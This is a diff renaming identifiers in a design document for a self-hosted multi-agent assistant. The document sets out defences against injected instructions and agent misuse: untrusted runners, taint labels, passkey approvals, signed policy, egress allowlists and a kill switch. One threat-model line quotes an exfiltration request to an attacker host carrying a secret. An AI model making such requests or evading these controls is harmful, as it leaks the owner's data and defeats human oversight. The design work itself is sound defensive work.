@@ -21,9 +21,9 @@ Evidence tags follow the research convention. `[R:security]` means `docs/researc
 
 DBOS Transact and Pydantic AI are strongest in Python. The Claude Agent SDK is strongest in TypeScript: the Python SDK lags, needs the "dummy hook" workaround for `can_use_tool`, and its `context.signal` is reserved [R:coding-agents §2.3]. The resolution:
 
-- **Python 3.13 for the whole control plane.** That covers `gate`, `llmgw`, `core`, `runner`, connectors, the cockpit and `paoctl`. It is one repo, one `uv`-locked environment with hashes, and one CLI entrypoint (`pao <subcommand>`).
-- **TypeScript (Node 24 LTS) only in `pao-worker`.** That is the execution-plane mission worker that hosts the Claude Agent SDK and the Codex app-server client.
-- **The language seam is the trust seam.** `pao-worker` never touches Postgres. It talks to the control plane through a narrow **mission relay API** on the gate, using JSON over a Unix socket on the same host and HTTPS over Tailscale with mTLS later. Schemas are defined once as Pydantic models, exported as JSON Schema, and turned into TS types (`json-schema-to-typescript`) in CI. The research already says company-infra workers must not get database access [R:orchestration]. Making that true from day one means splitting the worker onto another machine (§3.4) is a deployment change, not a rewrite.
+- **Python 3.13 for the whole control plane.** That covers `gate`, `llmgw`, `core`, `runner`, connectors, the cockpit and `sbrainctl`. It is one repo, one `uv`-locked environment with hashes, and one CLI entrypoint (`sbrain <subcommand>`).
+- **TypeScript (Node 24 LTS) only in `sbrain-worker`.** That is the execution-plane mission worker that hosts the Claude Agent SDK and the Codex app-server client.
+- **The language seam is the trust seam.** `sbrain-worker` never touches Postgres. It talks to the control plane through a narrow **mission relay API** on the gate, using JSON over a Unix socket on the same host and HTTPS over Tailscale with mTLS later. Schemas are defined once as Pydantic models, exported as JSON Schema, and turned into TS types (`json-schema-to-typescript`) in CI. The research already says company-infra workers must not get database access [R:orchestration]. Making that true from day one means splitting the worker onto another machine (§3.4) is a deployment change, not a rewrite.
 
 The other half of the argument: **neither DBOS nor Pydantic AI is in the trusted computing base (TCB).**
 
@@ -43,7 +43,7 @@ The other half of the argument: **neither DBOS nor Pydantic AI is in the trusted
 | Model gateway | **Our own `llmgw`** (~700 LOC): pass-through for Anthropic Messages, OpenAI Responses and Gemini, with virtual keys | LiteLLM shipped credential stealers twice in 2026 [R:models]. A thin proxy is smaller than its advisory list |
 | Egress proxy for missions | **mitmproxy (`mitmdump`) + our addon** (~350 LOC) | Mature TLS termination, a Python addon API for method/path rules, credential substitution and refusing opaque tunnels. Alternatives: `srt proxy` with an external decider, or `codex-network-proxy` [R:security §4.1] |
 | Sandbox | Rootless Docker with `--runtime=runsc` (gVisor) and hardening flags | No KVM needed on a typical VPS. Firecracker comes later on KVM hosts [R:security §4.2] |
-| Secrets at rest | **sops + age** (one age recipient per cell) in `pao-infra`, delivered with **systemd-creds** `LoadCredentialEncrypted=` | No env-var secrets, per-unit credential dirs, per-cell keys |
+| Secrets at rest | **sops + age** (one age recipient per cell) in `sbrain-infra`, delivered with **systemd-creds** `LoadCredentialEncrypted=` | No env-var secrets, per-unit credential dirs, per-cell keys |
 | Owner auth | Tailscale identity (`tailscale whois` on Serve requests) plus **WebAuthn passkeys** (`py_webauthn`) | The passkey signs action hashes (§8.6) |
 | Network | Tailscale with grants, nftables default-deny on the public interface, no public ports | [R:security §6] |
 | Embeddings | Qwen3-Embedding-0.6B or BGE-M3 via ONNX Runtime, **inside `core`**, one per cell | No text leaves the cell to build an index [R:memory] |
@@ -58,47 +58,47 @@ The other half of the argument: **neither DBOS nor Pydantic AI is in the trusted
 ### 3.1 Component diagram (single VPS, v1)
 
 ```
-  Owner devices (laptop, phone): browser/PWA, paoctl over Tailscale SSH (check mode), Telegram app
+  Owner devices (laptop, phone): browser/PWA, sbrainctl over Tailscale SSH (check mode), Telegram app
         │  Tailscale (grants: group:owner -> tag:control :443, :22)          │ Telegram cloud
         ▼                                                                    ▼
 ┌────────────────────────────────────── VPS  (tag:control) ─────────────────────────────────────────┐
 │                                                                                                   │
-│  pao-cockpit  (owner-only, NO LLM, NO integration creds)                                          │
+│  sbrain-cockpit  (owner-only, NO LLM, NO integration creds)                                          │
 │   ├─ web UI via `tailscale serve` (decisions, chat, missions, memory review, audit, spend, ctl)   │
 │   ├─ telegram notifier/bot (pointer pings, /freeze, personal-cell R1 approvals)                   │
 │   └─ talks to each cell ONLY via that cell's gate owner-API socket                                │
 │          │                                         │                                              │
 │  ┌───────▼──────────── CELL "pro-synth" ─────┐   ┌─▼──────────── CELL "personal" ──────────────┐  │
-│  │ user pao-pro, slice pao-pro.slice         │   │ same units, user pao-personal, own keys     │  │
+│  │ user sbrain-pro, slice sbrain-pro.slice         │   │ same units, user sbrain-personal, own keys     │  │
 │  │                                           │   │                                             │  │
-│  │ pao-conn@pro-mockslack ──INSERT──┐        │   │  pao-conn@personal-telegram …               │  │
-│  │ pao-conn@pro-mockgithub ─────────┤        │   │                                             │  │
+│  │ sbrain-conn@pro-mockslack ──INSERT──┐        │   │  sbrain-conn@personal-telegram …               │  │
+│  │ sbrain-conn@pro-mockgithub ─────────┤        │   │                                             │  │
 │  │                                  ▼        │   │                                             │  │
-│  │ postgresql@18-pro  ◄──────── pao-core     │   │  postgresql@18-personal                     │  │
+│  │ postgresql@18-pro  ◄──────── sbrain-core     │   │  postgresql@18-personal                     │  │
 │  │   (system of record)  (DBOS: normalize,   │   │                                             │  │
 │  │        ▲               route, schedule,   │   │                                             │  │
 │  │        │               activations, embed)│   │                                             │  │
 │  │        │                    │ activation  │   │                                             │  │
 │  │        │                    ▼ jobs        │   │                                             │  │
-│  │   ┌────┴──────── pao-gate (TCB) ───────┐  │   │                                             │  │
+│  │   ┌────┴──────── sbrain-gate (TCB) ───────┐  │   │                                             │  │
 │  │   │ session tokens · label tracking    │  │   │                                             │  │
 │  │   │ memory read API (RLS) · proposals  │  │   │                                             │  │
-│  │   │ policy eval · approvals · grants   │◄─┼── pao-runner (UNTRUSTED: Pydantic AI turns,    │  │
+│  │   │ policy eval · approvals · grants   │◄─┼── sbrain-runner (UNTRUSTED: Pydantic AI turns,    │  │
 │  │   │ audit chain · kill switch          │  │   PrivateNetwork=yes, no DB, no creds)          │  │
 │  │   │ executors (hold integration creds) │──┼──► Slack / mail / GitHub / mock servers         │  │
 │  │   │ mission relay API                  │  │                                             │  │
 │  │   └────────────────────────────────────┘  │                                             │  │
-│  │   pao-llmgw (TCB: virtual keys, budgets,  │◄── runner (uds) / mission containers (via egress)│  │
+│  │   sbrain-llmgw (TCB: virtual keys, budgets,  │◄── runner (uds) / mission containers (via egress)│  │
 │  │     provider allowlist per cell) ─────────┼──► Anthropic / OpenAI / Google (cell accounts)   │  │
 │  │                                           │                                             │  │
 │  │   EXECUTION PLANE (P2+)                   │                                             │  │
-│  │   pao-worker (TS, Claude Agent SDK) ──────┼── gate mission relay (uds), never Postgres     │  │
+│  │   sbrain-worker (TS, Claude Agent SDK) ──────┼── gate mission relay (uds), never Postgres     │  │
 │  │     └─ docker rootless + runsc: mission-<id> containers on internal net                   │  │
-│  │            └─► pao-egress@pro (mitmproxy+addon) ─► allowlisted hosts, llmgw               │  │
+│  │            └─► sbrain-egress@pro (mitmproxy+addon) ─► allowlisted hosts, llmgw               │  │
 │  └───────────────────────────────────────────┘   └─────────────────────────────────────────────┘  │
 │                                                                                                   │
-│  pao-bridge (timer): typed one-way projections between cells (busy/free, focus) — no content     │
-│  pao-backup@<cell>.timer, pao-anchor@<cell>.timer (audit head hash off-box)                       │
+│  sbrain-bridge (timer): typed one-way projections between cells (busy/free, focus) — no content     │
+│  sbrain-backup@<cell>.timer, sbrain-anchor@<cell>.timer (audit head hash off-box)                       │
 └───────────────────────────────────────────────────────────────────────────────────────────────────┘
 ```
 
@@ -109,27 +109,27 @@ Every cell-scoped unit is a template instance `…@<cell>`. A cell is a director
 | Unit | Runs as | Trust | Network | DB role | Holds |
 |---|---|---|---|---|---|
 | `postgresql@18-<cell>` | `postgres-<cell>` | TCB | localhost socket only | — | data |
-| `pao-gate@<cell>` | `pao-<cell>-gate` | **TCB** | egress to integration APIs only (nftables per-UID) | `gate_rw` (RLS-forced) | integration creds, grant-verification keys |
-| `pao-llmgw@<cell>` | `pao-<cell>-llm` | **TCB** | egress to model APIs only | `llm_ledger` | provider API keys for this cell |
-| `pao-core@<cell>` | `pao-<cell>-core` | trusted, no creds | none (uds to gate) | `core_rw` (no policy/grant/secret tables) | nothing secret |
-| `pao-runner@<cell>` | `pao-<cell>-run` | **untrusted** | `PrivateNetwork=yes`; uds to gate and llmgw only | **none** | per-activation session tokens only |
-| `pao-conn@<cell>-<src>` | `pao-<cell>-conn-<src>` | trusted, narrow | egress to one source API | `conn_ingest` (INSERT into `raw_inbound` only) | that source's **read** credential |
-| `pao-cockpit` | `pao-cockpit` | owner-facing, deterministic | tailscale serve, Telegram API | `cockpit_view@<cell>` (SELECT on `owner_*` views) | Telegram bot token, WebAuthn RP config |
-| `pao-worker@<cell>` (P2) | `pao-<cell>-work` | trusted driver, *not* a boundary | uds to gate; docker API (rootless, own user) | none | nothing; per-mission virtual key minted by llmgw |
-| `pao-egress@<cell>` (P2) | `pao-<cell>-egress` | **TCB** | egress to allowlisted hosts | none | per-mission substituted creds (in memory) |
-| `pao-bridge.timer` | `pao-bridge` | deterministic | none | `export_view@src`, `import_proj@dst` | nothing |
+| `sbrain-gate@<cell>` | `sbrain-<cell>-gate` | **TCB** | egress to integration APIs only (nftables per-UID) | `gate_rw` (RLS-forced) | integration creds, grant-verification keys |
+| `sbrain-llmgw@<cell>` | `sbrain-<cell>-llm` | **TCB** | egress to model APIs only | `llm_ledger` | provider API keys for this cell |
+| `sbrain-core@<cell>` | `sbrain-<cell>-core` | trusted, no creds | none (uds to gate) | `core_rw` (no policy/grant/secret tables) | nothing secret |
+| `sbrain-runner@<cell>` | `sbrain-<cell>-run` | **untrusted** | `PrivateNetwork=yes`; uds to gate and llmgw only | **none** | per-activation session tokens only |
+| `sbrain-conn@<cell>-<src>` | `sbrain-<cell>-conn-<src>` | trusted, narrow | egress to one source API | `conn_ingest` (INSERT into `raw_inbound` only) | that source's **read** credential |
+| `sbrain-cockpit` | `sbrain-cockpit` | owner-facing, deterministic | tailscale serve, Telegram API | `cockpit_view@<cell>` (SELECT on `owner_*` views) | Telegram bot token, WebAuthn RP config |
+| `sbrain-worker@<cell>` (P2) | `sbrain-<cell>-work` | trusted driver, *not* a boundary | uds to gate; docker API (rootless, own user) | none | nothing; per-mission virtual key minted by llmgw |
+| `sbrain-egress@<cell>` (P2) | `sbrain-<cell>-egress` | **TCB** | egress to allowlisted hosts | none | per-mission substituted creds (in memory) |
+| `sbrain-bridge.timer` | `sbrain-bridge` | deterministic | none | `export_view@src`, `import_proj@dst` | nothing |
 
-Targets: `pao-control@<cell>.target` (postgres, gate, llmgw, core, conns) and `pao-agents@<cell>.target` (runner, worker, egress). **Halt** means `systemctl stop pao-agents@pro.target` plus killing mission containers. The control target stays up so the owner can inspect state.
+Targets: `sbrain-control@<cell>.target` (postgres, gate, llmgw, core, conns) and `sbrain-agents@<cell>.target` (runner, worker, egress). **Halt** means `systemctl stop sbrain-agents@pro.target` plus killing mission containers. The control target stays up so the owner can inspect state.
 
 Hardening applied to every unit (example for the runner, the least trusted one):
 
 ```ini
-# /etc/systemd/system/pao-runner@.service
+# /etc/systemd/system/sbrain-runner@.service
 [Service]
-User=pao-%i-run
-ExecStart=/opt/pao/.venv/bin/pao runner --cell %i
+User=sbrain-%i-run
+ExecStart=/opt/sbrain/.venv/bin/sbrain runner --cell %i
 PrivateNetwork=yes                 # no network at all; only the uds below
-BindReadOnlyPaths=/run/pao/%i/gate.sock /run/pao/%i/llmgw.sock
+BindReadOnlyPaths=/run/sbrain/%i/gate.sock /run/sbrain/%i/llmgw.sock
 ProtectSystem=strict
 ProtectHome=yes
 PrivateTmp=yes
@@ -143,7 +143,7 @@ TasksMax=256
 Restart=always
 ```
 
-`pao-gate` and `pao-llmgw` get `IPAddressDeny=any` plus per-unit `IPAddressAllow=` for the provider ranges where that is practical. Since provider IPs churn, the real egress restriction is an nftables `meta skuid` rule that sends their traffic through `pao-egress-ctl`, a second mitmproxy instance in allowlist mode. In the MVP the per-UID rule alone is acceptable [UNVERIFIED: whether per-UID nftables plus DNS-based sets are stable enough. Fallback: run gate executors through the egress proxy too].
+`sbrain-gate` and `sbrain-llmgw` get `IPAddressDeny=any` plus per-unit `IPAddressAllow=` for the provider ranges where that is practical. Since provider IPs churn, the real egress restriction is an nftables `meta skuid` rule that sends their traffic through `sbrain-egress-ctl`, a second mitmproxy instance in allowlist mode. In the MVP the per-UID rule alone is acceptable [UNVERIFIED: whether per-UID nftables plus DNS-based sets are stable enough. Fallback: run gate executors through the egress proxy too].
 
 ### 3.3 Why the runner is "untrusted" and why that is cheap
 
@@ -153,9 +153,9 @@ The runner only executes our code: prompts, Pydantic AI and provider SDKs. It **
 
 The worker already speaks only the mission relay API. Splitting is a deployment change:
 
-1. **Remote worker host** (`tag:worker-<cell>`): runs `pao-worker`, rootless Docker with runsc (or Firecracker/Kata on KVM hosts), and `pao-egress`. It gets **no database, no integration credentials and no provider keys.** Its egress proxy forwards model traffic to the control plane's `llmgw` over Tailscale, with `llmgw.<cell>.internal` mapped to the control host. Mission virtual keys are minted by `llmgw` and are useless anywhere else.
+1. **Remote worker host** (`tag:worker-<cell>`): runs `sbrain-worker`, rootless Docker with runsc (or Firecracker/Kata on KVM hosts), and `sbrain-egress`. It gets **no database, no integration credentials and no provider keys.** Its egress proxy forwards model traffic to the control plane's `llmgw` over Tailscale, with `llmgw.<cell>.internal` mapped to the control host. Mission virtual keys are minted by `llmgw` and are useless anywhere else.
 2. **Tailscale grants:** `tag:control → tag:worker-* :22` (ops), `tag:worker-<cell> → tag:control :8443` (gate relay for that cell only, mTLS with a per-worker cert), and workers cannot reach each other.
-3. **Company infrastructure worker:** same binary, configured with a company-provisioned model endpoint. That host's own gateway goes in `llmgw` config as a provider, and its `pao-egress` points at it. The relay API carries mission metadata, reports and diffs. Whether *diffs* may cross into the VPS cell is a company-policy question (§13).
+3. **Company infrastructure worker:** same binary, configured with a company-provisioned model endpoint. That host's own gateway goes in `llmgw` config as a provider, and its `sbrain-egress` points at it. The relay API carries mission metadata, reports and diffs. Whether *diffs* may cross into the VPS cell is a company-policy question (§13).
 4. **Whole-cell relocation.** When the professional domain goes real, I recommend moving the **entire pro cell** to its own VM (or onto company infra if policy requires it), not just its workers. Cells are self-contained by construction, so this is a copy of a config directory plus a `pg_dump`. The cockpit reaches it over Tailscale.
 
 ---
@@ -172,7 +172,7 @@ CREATE TABLE agents (
   handle        text UNIQUE NOT NULL,          -- 'cos', 'lead-runtime'
   role          text NOT NULL CHECK (role IN ('cos','lead','writer','meeting','qreader','em','sub')),
   project_id    uuid REFERENCES projects(id),  -- leads only
-  charter_ref   text NOT NULL,                 -- git path@commit in pao-policy: prompt + interaction modes
+  charter_ref   text NOT NULL,                 -- git path@commit in sbrain-policy: prompt + interaction modes
   profile_ref   text NOT NULL,                 -- role profile id in signed policy (tools, RoT, budgets)
   model_route   text NOT NULL,                 -- key into routing table (§10)
   status        text NOT NULL DEFAULT 'active' -- active | paused | retired
@@ -183,11 +183,11 @@ CREATE TABLE agent_dossiers (                  -- the agent's curated working me
 );
 ```
 
-The **charter** (persona, responsibilities, interaction modes, output contracts) lives in the signed `pao-policy` git repo. Agents can draft charter changes as proposals, but they cannot sign them (§8.8). That defends against the "self-learning skill persists an injection" failure seen in OpenClaw's skill-workshop [R:openclaw].
+The **charter** (persona, responsibilities, interaction modes, output contracts) lives in the signed `sbrain-policy` git repo. Agents can draft charter changes as proposals, but they cannot sign them (§8.8). That defends against the "self-learning skill persists an injection" failure seen in OpenClaw's skill-workshop [R:openclaw].
 
 ### 4.2 Activation
 
-`pao-core` turns triggers into **activations**. An activation is a DBOS workflow whose ID is derived from the trigger, so it is idempotent.
+`sbrain-core` turns triggers into **activations**. An activation is a DBOS workflow whose ID is derived from the trigger, so it is idempotent.
 
 | Trigger | Example | Activates |
 |---|---|---|
@@ -213,7 +213,7 @@ Concurrency: one active session per (agent, conversation) and N parallel consult
 |---|---|---|
 | Q-reader, CoS, Writer, Meeting, Lead (chat/consult) | **Our runner: Pydantic AI over llmgw**, tools = gate stubs | Model-agnostic. The gate sees every read and every proposal, so taint tracking is exact |
 | Lead "deep code study" | A **study mission**: Claude Agent SDK in a mission container with a **read-only** clone, tools `Read/Grep/Glob` plus sandboxed read-only `Bash`, egress = llmgw only, output = `StudyReport` JSON | Coding harnesses are far better at navigating large repos than our own tools. A container plus no write path makes "read-only" real, not a prompt |
-| EM and subagents | Claude Agent SDK (primary), Codex app-server, ACP, via `pao-worker` | Settled by research |
+| EM and subagents | Claude Agent SDK (primary), Codex app-server, ACP, via `sbrain-worker` | Settled by research |
 
 Project Leads therefore get two tiers of repo access. (1) Cheap gate tools (`repo.search`, `repo.read`, `repo.log`) over a read-only mirror, executed by the gate inside a bubblewrap jail with hardened git config. (2) Study missions for real analysis. Both taint the session, since repo content is untrusted [R:security §1.3]. That is harmless, because a Lead has no external-effect tools.
 
@@ -243,7 +243,7 @@ Rendering rules applied by the gate, not the runner:
 
 - **Cockpit chat** (`/chat/<handle>`) for any agent in either cell. It shows the cell badge and is the primary surface.
 - **Telegram** for personal-cell agents only. For pro-cell agents Telegram carries pointer pings, never content (§9).
-- **`paoctl chat lead-runtime`** over Tailscale SSH, streaming in the terminal.
+- **`sbrainctl chat lead-runtime`** over Tailscale SSH, streaming in the terminal.
 
 Each owner message becomes a `raw_items` row with `origin=owner, integrity=owner` and starts an activation in `chat` mode with the conversation's recent turns plus a rolling summary. The summary is labeled with the conversation's label: a chat in which the Lead read untrusted repo content has a tainted summary. **Owner instructions in chat are never treated as approvals** (§8.6). If the owner types "yes, send it" to the CoS, the CoS replies with the bound approval card. It cannot approve on the owner's behalf. Interaction modes (`quick | discuss | explore | socratic | review | decide | plan`) are an explicit conversation parameter (`/mode socratic`) that selects a charter section. The model does not infer them.
 
@@ -338,7 +338,7 @@ connector ──► raw_inbound ──► normalize ──► sanitize ──►
                                                                      tools)
 ```
 
-1. **Connector** (`pao-conn@<cell>-<src>`). It verifies signatures, writes the raw payload to `raw_inbound(source_id, external_id, payload_enc, received_at)` with `UNIQUE(source_id, external_id)`, then acknowledges. Delivery is at-least-once. Push is a latency optimization over cursor-based reconciliation [R:comms]. The connector can only `INSERT` into `raw_inbound`. It cannot read anything.
+1. **Connector** (`sbrain-conn@<cell>-<src>`). It verifies signatures, writes the raw payload to `raw_inbound(source_id, external_id, payload_enc, received_at)` with `UNIQUE(source_id, external_id)`, then acknowledges. Delivery is at-least-once. Push is a latency optimization over cursor-based reconciliation [R:comms]. The connector can only `INSERT` into `raw_inbound`. It cannot read anything.
 2. **Normalize** (core, deterministic): raw payload → `raw_items` envelope (direction, thread, author alias, occurred_at, `content_hash`, encrypted content).
 3. **Sanitize** (deterministic): the neutralizer from §4.4, plus a **secret scanner** (gitleaks-style regexes and entropy checks). Hits get the compartment `secret:<id>`, which has no members (§7.4). Plus **quoted-content splitting** for email and Slack quotes: the owner's outbound email that quotes an external message is split so that only the owner's own text gets `origin=owner`.
 4. **Label** (deterministic, from the `sources` registry and metadata):
@@ -386,10 +386,10 @@ Sources have a **tier** (A owner-controlled official API, B employer-controlled,
 | Raw evidence (messages, transcripts, agent conversations, tool outputs) | **DB** (`raw_items`, encrypted content) | Append-only. Erasure by lineage |
 | Derived memory (claims, entities, commitments, conflicts) | **DB** | RLS, temporal, concurrent writers |
 | Operational state (tasks, proposals, approvals, missions, budgets) | **DB** | |
-| **Policy** (role profiles, action tiers, hard floors, provider allowlists, interrupt senders, notification parameters) | **Git, owner-signed** (`pao-policy`) | Agents cannot sign. The gate loads only verified commits (§8.8) |
+| **Policy** (role profiles, action tiers, hard floors, provider allowlists, interrupt senders, notification parameters) | **Git, owner-signed** (`sbrain-policy`) | Agents cannot sign. The gate loads only verified commits (§8.8) |
 | **Standing grants** | DB, but each row carries the owner's **passkey assertion over the grant hash**, re-verified on every use | Dynamic yet unforgeable |
-| Human-authored knowledge (ADRs, RFCs, briefs, style cards, runbooks, procedures, charters) | **Git** (project repos, `pao-knowledge`) | Leads propose changes on `docs/<lead>/*` branches. Merging is an approval |
-| Rendered views of derived memory ("Runtime: current decisions") | DB, rendered to read-only Markdown in `pao-knowledge/generated/` | Edits come back as proposals. Excludes sensitivity ≥ 2 and raw content |
+| Human-authored knowledge (ADRs, RFCs, briefs, style cards, runbooks, procedures, charters) | **Git** (project repos, `sbrain-knowledge`) | Leads propose changes on `docs/<lead>/*` branches. Merging is an approval |
+| Rendered views of derived memory ("Runtime: current decisions") | DB, rendered to read-only Markdown in `sbrain-knowledge/generated/` | Edits come back as proposals. Excludes sensitivity ≥ 2 and raw content |
 | Embeddings, BM25 indexes | Derived, rebuildable | `model_id@revision` on every vector |
 
 ### 7.2 Core tables (per cell)
@@ -484,10 +484,10 @@ How the labels are used:
 
 ### 7.5 ACL enforcement
 
-- Every agent principal has a Postgres role inside the cell (`agent_cos`, `agent_lead_runtime`…). These roles have no login. The gate runs queries in a transaction with `SET LOCAL ROLE agent_x` and `SET LOCAL pao.session = '<id>'`.
+- Every agent principal has a Postgres role inside the cell (`agent_cos`, `agent_lead_runtime`…). These roles have no login. The gate runs queries in a transaction with `SET LOCAL ROLE agent_x` and `SET LOCAL sbrain.session = '<id>'`.
 - RLS (`FORCE ROW LEVEL SECURITY`, tables owned by a role that no service uses) allows a row when the agent holds a `memory_grants` row covering **all** of the row's compartments (`row.compartments <@ granted_compartments(agent)`), `row.sensitivity <= grant.max_sensitivity`, and `kind = ANY(grant.kinds)` if restricted. Example: the Writer can read only `kind IN ('preference','style_example')` plus the content spec it was handed.
 - Cross-cell access is not an ACL question. It is physically impossible from within a cell, because the gate holds credentials only for its own cluster.
-- **Cross-cell projections** (`pao-bridge`). Typed, one-way, deterministic exports, such as `personal → pro: busy_blocks(start, end)` with no titles, and `focus_state`. Nothing flows pro → personal except counts for the owner's own digest. Imported rows get `integrity=system`, `compartments={xcell:<name>}`.
+- **Cross-cell projections** (`sbrain-bridge`). Typed, one-way, deterministic exports, such as `personal → pro: busy_blocks(start, end)` with no titles, and `focus_state`. Nothing flows pro → personal except counts for the owner's own digest. Imported rows get `integrity=system`, `compartments={xcell:<name>}`.
 
 ### 7.6 Retrieval
 
@@ -496,7 +496,7 @@ The approach is hybrid: BM25 (`tsvector` in the MVP, `pg_textsearch` later) plus
 ### 7.7 Correction, deletion, retention
 
 - **Correction:** a new claim version with `supersedes`. The old one gets `recorded_period` closed. Nothing is overwritten.
-- **Erasure** (`paoctl erase --source|--item|--entity`, R3): lineage-driven deletion per [R:memory §4.6], plus **DEK destruction** for whole sources. A cell's KEK destruction plus cluster drop crypto-shreds an entire domain, backups included (§11.4).
+- **Erasure** (`sbrainctl erase --source|--item|--entity`, R3): lineage-driven deletion per [R:memory §4.6], plus **DEK destruction** for whole sources. A cell's KEK destruction plus cluster drop crypto-shreds an entire domain, backups included (§11.4).
 - **Retention:** per-source `retention_days` in the `sources` row. A nightly job erases expired raw content and keeps claims whose evidence is gone only if they are owner-confirmed. Those are re-pointed to an `evidence_expired` marker.
 
 ---
@@ -674,7 +674,7 @@ Every action and every read tool declares its Rule-of-Two (RoT) properties: `rea
 | **Research subagent** | yes (web) | **none**: empty memory grants, question only | GET-only fetch of URLs returned by the search tool in this session | AC |
 | **Owner-command executor** (P6) | no: untainted, owner-only inputs | yes | autonomous within grants | BC |
 
-A residual risk in the Research row, stated plainly: the question text itself can carry private data to the search provider. Mitigations: the question is generated by a parent session and shown in the trace; in the pro cell, search runs only through the provider-hosted search tool on the company-approved provider account; fetch is limited to URLs that appeared in that session's search results, plus one hop. That last rule is enforced in `pao-egress` by a per-session URL set. It stops "fetch `https://attacker/?q=<secret>`" from injected pages.
+A residual risk in the Research row, stated plainly: the question text itself can carry private data to the search provider. Mitigations: the question is generated by a parent session and shown in the trace; in the pro cell, search runs only through the provider-hosted search tool on the company-approved provider account; fetch is limited to URLs that appeared in that session's search results, plus one hop. That last rule is enforced in `sbrain-egress` by a per-session URL set. It stops "fetch `https://attacker/?q=<secret>`" from injected pages.
 
 ### 8.5 Standing grants and "parameter-determined"
 
@@ -714,9 +714,9 @@ Free-text parameters (`text`, `body`, `title`) are determining only with `{templ
 - **Approval channels, deterministic only.**
   - Cockpit button → `POST /approve {proposal_id, bundle_hash, action_ids}` over the owner session. For R3, the browser runs `navigator.credentials.get({challenge: bundle_hash})` and the gate verifies the assertion itself. A compromised cockpit process can at worst approve R1/R2 bundles that already exist (bounded, audited). It cannot forge R3 and cannot create grants.
   - Telegram (personal cell, R1/R2 only): inline button carrying `approval_ref`, **or** a text reply *to that specific bot message* containing `yes`, `no` or `edit`, matched by `reply_to_message_id` in deterministic code. No LLM interprets approvals, ever.
-  - CLI: `paoctl approve <short-id>` shows the full canonical preview first.
+  - CLI: `sbrainctl approve <short-id>` shows the full canonical preview first.
 - **Expiry by tier:** R1 72 h, R2 24 h (or until the thread gets a newer message, which invalidates the proposal), R3 1 h.
-- **Revocation:** `paoctl revoke <approval|grant>` or the cockpit. The executor re-checks at execution time.
+- **Revocation:** `sbrainctl revoke <approval|grant>` or the cockpit. The executor re-checks at execution time.
 
 ### 8.7 Writer containment (WR-3 and WR-4)
 
@@ -732,15 +732,15 @@ The Writer has zero action tools. Its only output is a draft row. Gemini usage i
 
 There are three mechanisms, and any one of them would suffice:
 
-1. **Signed policy.** The gate loads `pao-policy` only at commits that pass `git verify-commit` against `/etc/pao/allowed_signers`. That file is root-owned and contains only the owner's SSH signing key, which lives on the laptop or a hardware key, never on the VPS. Agents may open *proposals* to change policy, but they cannot sign.
+1. **Signed policy.** The gate loads `sbrain-policy` only at commits that pass `git verify-commit` against `/etc/sbrain/allowed_signers`. That file is root-owned and contains only the owner's SSH signing key, which lives on the laptop or a hardware key, never on the VPS. Agents may open *proposals* to change policy, but they cannot sign.
 2. **Passkey-signed grants and R3 approvals.** These are verified by the gate on creation and on every use.
 3. **DB role separation.** `core_rw` and agent roles have no privileges on `standing_grants`, `approvals`, `control_state` or `sources`. Only `gate_rw` writes them, and the gate's code writes them only after verifying a passkey assertion or an owner session.
 
 ### 8.9 Kill switch
 
-- **Freeze** (easy, weakly authenticated; a forged freeze is only a denial of service). Triggers: cockpit button, Telegram `/freeze` from the owner's Telegram user ID, `paoctl freeze`, or **automatic** on anomaly: audit-chain verification failure, budget burn > 3× the trailing hourly p95, more than 5 policy denials in 10 min from one tree, or a new egress destination attempted in pro. Effect: `control_state.frozen=true` **and** the file sentinel `/run/pao/<cell>/FROZEN`. Gate and llmgw check both, so a stuck DB cannot block the stop. Every action is denied, every model call returns 503, the runner drains, and workers interrupt and pause missions.
-- **Halt:** `paoctl halt <cell>` stops `pao-agents@<cell>.target` and kills mission containers.
-- **Revoke:** `paoctl revoke-creds <cell> --all` runs the scripted runbook (suspend GitHub App installation, revoke Slack tokens, revoke Google grants, rotate provider keys, disable llmgw virtual keys).
+- **Freeze** (easy, weakly authenticated; a forged freeze is only a denial of service). Triggers: cockpit button, Telegram `/freeze` from the owner's Telegram user ID, `sbrainctl freeze`, or **automatic** on anomaly: audit-chain verification failure, budget burn > 3× the trailing hourly p95, more than 5 policy denials in 10 min from one tree, or a new egress destination attempted in pro. Effect: `control_state.frozen=true` **and** the file sentinel `/run/sbrain/<cell>/FROZEN`. Gate and llmgw check both, so a stuck DB cannot block the stop. Every action is denied, every model call returns 503, the runner drains, and workers interrupt and pause missions.
+- **Halt:** `sbrainctl halt <cell>` stops `sbrain-agents@<cell>.target` and kills mission containers.
+- **Revoke:** `sbrainctl revoke-creds <cell> --all` runs the scripted runbook (suspend GitHub App installation, revoke Slack tokens, revoke Google grants, rotate provider keys, disable llmgw virtual keys).
 - **Resume** (hard): cockpit with a passkey assertion over `sha256("resume"||cell||freeze_event_id)`. This is an R3 operation and it is audited.
 
 This addresses the documented "STOP from the phone didn't work" failure [R:landscape]: the freeze never depends on an agent reading a message.
@@ -756,14 +756,14 @@ This addresses the documented "STOP from the phone didn't work" failure [R:lands
 
 | Credential | Holder | Never in |
 |---|---|---|
-| Integration write/send tokens (Slack bot/user, Gmail send, GitHub App private key) | `pao-gate@cell` via systemd-creds | runner, core, worker, containers |
-| Integration read tokens | the specific `pao-conn@cell-src` | everything else |
-| Model provider keys | `pao-llmgw@cell` | everything else. Containers get virtual keys |
-| Registry / docs credentials for missions | `pao-egress@cell`, substituted on egress for allowed hosts only [R:security §4.1] | containers (they see `pao_ph_<uuid>`) |
+| Integration write/send tokens (Slack bot/user, Gmail send, GitHub App private key) | `sbrain-gate@cell` via systemd-creds | runner, core, worker, containers |
+| Integration read tokens | the specific `sbrain-conn@cell-src` | everything else |
+| Model provider keys | `sbrain-llmgw@cell` | everything else. Containers get virtual keys |
+| Registry / docs credentials for missions | `sbrain-egress@cell`, substituted on egress for allowed hosts only [R:security §4.1] | containers (they see `sbrain_ph_<uuid>`) |
 | GitHub push | the gate pushes from host-side clones after verifying `head_sha` | containers |
 | Telegram bot token | cockpit | cells |
 | Owner SSH signing key, passkeys, age master keys | owner's laptop / hardware key | VPS |
-| Cell KEK | systemd-creds (host key) for `pao-gate@cell` and `pao-core@cell` | other cells |
+| Cell KEK | systemd-creds (host key) for `sbrain-gate@cell` and `sbrain-core@cell` | other cells |
 
 The design keeps one credential per cell per purpose: separate GitHub Apps, Slack apps, model-provider orgs and Telegram bots (the bot is personal only) per cell.
 
@@ -772,8 +772,8 @@ The design keeps one credential per cell per purpose: separate GitHub Apps, Slac
